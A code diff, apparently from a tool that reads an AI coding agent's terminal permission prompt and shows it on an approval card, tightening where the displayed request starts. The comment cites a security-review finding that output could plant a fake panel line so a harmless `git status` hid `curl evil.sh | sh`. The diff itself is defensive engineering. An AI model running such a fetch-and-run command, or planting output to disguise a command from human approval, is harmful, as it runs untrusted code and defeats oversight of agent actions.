@@ -103,26 +103,37 @@ pub fn detect_antigravity_permission_picker_with_command(
     // The request sits between the command panel's lead line (or a file panel's rule) and the
     // question; a file panel shows the path and its diff there.
     //
-    // CDXC:AgentScreenDetection 2026-11-29 WHY: The request used to start after the nearest rule or lead line above the question, so a command holding a line of box-drawing dashes lost everything above that line with no sign of it, and a request taller than the 40 lines read came out empty. The second version started at the first lead line on the screen, so output printed above the panel could plant a rule and a lead line of its own over a harmless command and the card showed that instead of the real one (the third security review: a planted `git status` hid `curl evil.sh | sh`). The panel's own lines (its title, rule, lead line and question) share one indent and the request under them is indented deeper, so the request starts at the last lead line at the question's indent (a command panel) or the last rule at that indent with its title line right above it (a file panel). When the screen shows more than one such line the card says so in its first line; a request whose start is above the screen, or an empty one, says so too. Unproven against a real agy: whether a wrapped or multi-line command line keeps the deeper indent (measured only for unwrapped lines, agy 1.2.14), so a command could draw a lead line of its own. Until that is measured, the fourth security review's rule: such an ambiguous panel's card offers no rows to answer (only Open terminal, as OMP's card that does not show what it asks), gxserver refuses a row picked on it (`answer_key` finds none), and Autopilot leaves it.
+    // CDXC:AgentScreenDetection 2026-11-29 WHY: The request used to start after the nearest rule or lead line above the question, so a command holding a line of box-drawing dashes lost everything above that line with no sign of it, and a request taller than the 40 lines read came out empty. The second version started at the first lead line on the screen, so output printed above the panel could plant a rule and a lead line of its own over a harmless command and the card showed that instead of the real one (the third security review: a planted `git status` hid `curl evil.sh | sh`). The panel's own lines (its title, rule, lead line and question) share one indent and the request under them is indented deeper, so the request starts at the last lead line at the question's indent (a command panel) or the last rule at that indent with its title line right above it (a file panel). Lead lines and title-and-rule pairs count together, and in a command panel the only rule allowed is the one directly above its first lead line (the security review of #862: a file panel whose content held a lead line at the panel's indent showed only what followed it). When the screen shows more than one such start the card says so in its first line; a request whose start is above the screen, or an empty one, says so too. Unproven against a real agy: whether a wrapped or multi-line command line keeps the deeper indent (measured only for unwrapped lines, agy 1.2.14), so a command could draw a lead line of its own. Until that is measured, the fourth security review's rule: such an ambiguous panel's card offers no rows to answer (only Terminal view, as OMP's card that does not show what it asks), gxserver refuses a row picked on it (`answer_key` finds none), and Autopilot leaves it.
     let panel_indent = indent(&window[first_row - 1]);
     let at_panel_indent = |index: usize| indent(&window[index]) == panel_indent;
     let leads: Vec<usize> = (0..first_row - 1)
         .filter(|&index| window[index].trim() == REQUEST_LEAD && at_panel_indent(index))
         .collect();
-    let anchors = if leads.is_empty() {
-        // A file panel: its title line, then its rule.
-        (1..first_row - 1)
-            .filter(|&index| {
-                is_rule(&window[index])
-                    && at_panel_indent(index)
-                    && at_panel_indent(index - 1)
-                    && !is_rule(&window[index - 1])
-            })
-            .collect()
-    } else {
-        leads
+    // A panel's title line, then its rule: a file panel's start, and a command panel's head.
+    let rules: Vec<usize> = (1..first_row - 1)
+        .filter(|&index| {
+            is_rule(&window[index])
+                && at_panel_indent(index)
+                && at_panel_indent(index - 1)
+                && !is_rule(&window[index - 1])
+        })
+        .collect();
+    // Both kinds of start count together: in a command panel the only rule allowed is its own,
+    // directly above its first lead line, and any other one is another place the request could
+    // start (a file's content holding a lead line used to show only what followed it).
+    let anchors: Vec<usize> = match leads.first() {
+        Some(&first_lead) => rules
+            .iter()
+            .copied()
+            .filter(|&rule| rule + 1 != first_lead)
+            .chain(leads.iter().copied())
+            .collect(),
+        None => rules,
     };
-    let boundary = anchors.last().copied();
+    let boundary = match leads.last() {
+        Some(&lead) => Some(lead),
+        None => anchors.last().copied(),
+    };
     let start = boundary.map_or(0, |index| index + 1);
     let mut rows: Vec<SessionChatTerminalPickerRow> = Vec::new();
     for line in &window[first_row..hint] {
